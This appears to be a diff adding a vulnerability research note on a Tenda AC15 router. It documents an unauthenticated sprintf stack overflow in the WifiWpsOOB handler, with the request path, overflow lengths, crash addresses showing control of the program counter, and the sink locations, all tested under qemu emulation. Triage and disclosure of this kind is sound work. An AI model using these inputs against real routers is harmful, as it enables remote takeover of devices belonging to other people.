@@ -1,0 +1,9 @@
+Tenda AC15 V15.03.05.19 - WifiWpsOOB index sprintf overflow
+Vendor httpd under qemu-arm-static -strace, private netns.
+
+control  index=1     -> http 200, httpd alive
+i31      A*31        -> http 200, httpd dead, si_addr=0x3b414140
+i36      A*36        -> http 200, httpd dead, si_addr=0x41414140
+
+sink: sprintf(fp-0x1c, "%s;%s", index, "0") at 0x9ba68 / 0x9bb48
+entry: GET /goform/WifiWpsOOB/x.jpg?index=...  (no Cookie)
